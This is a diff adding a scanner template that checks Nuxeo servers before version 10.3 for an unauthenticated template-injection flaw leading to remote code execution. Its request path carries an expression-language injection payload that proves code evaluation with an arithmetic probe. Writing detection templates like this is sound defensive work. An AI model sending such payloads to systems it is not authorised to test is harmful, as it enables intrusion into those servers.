@@ -1,0 +1,29 @@
+id: nuxeo-ssti-rce
+name: Nuxeo <10.3 - Remote Code Execution
+author: madrobot
+severity: high
+description: Nuxeo prior to version 10.3 is susceptible to an unauthenticated remote code execution vulnerability via server-side template injection.
+tags:
+- nuxeo
+- ssti
+- rce
+- bypass
+- vuln
+- nuclei
+references:
+- https://nvd.nist.gov/vuln/detail/CVE-2018-16299
+info:
+  remediation: 'Upgrade Nuxeo to version 10.3 or later to mitigate this vulnerability.
+
+    '
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /nuxeo/login.jsp/pwn${31333333330+7}.xhtml
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: word
+    words:
+    - '31333333337'
